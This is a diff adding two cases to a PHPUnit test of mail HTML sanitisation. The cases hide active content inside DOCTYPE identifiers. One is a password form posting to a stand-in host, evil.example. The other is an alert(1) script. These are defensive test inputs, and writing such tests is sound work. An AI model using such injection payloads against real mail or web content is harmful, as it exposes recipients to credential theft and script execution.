@@ -91,6 +91,16 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
                 ['ession(', 'alert(1)'],
                 ['Hello'],
             ],
+            'active content in the doctype system identifier' => [
+                '<!DOCTYPE html SYSTEM "><form action=https://evil.example/c><input type=password name=p></form>"><html><body><p>Hello</p></body></html>',
+                ['<form', '<input', '<script', 'evil.example'],
+                ['Hello'],
+            ],
+            'active content in the system identifier of a public doctype' => [
+                '<!DOCTYPE html PUBLIC "x" "><script>alert(1)</script>"><html><body><p>Hello</p></body></html>',
+                ['<form', '<input', '<script', 'evil.example'],
+                ['Hello'],
+            ],
             'select and textarea' => [
                 '<p>Hello</p><select name="s"><option>one</option></select><textarea name="t">x</textarea>',
                 ['<select', '<option', '<textarea'],
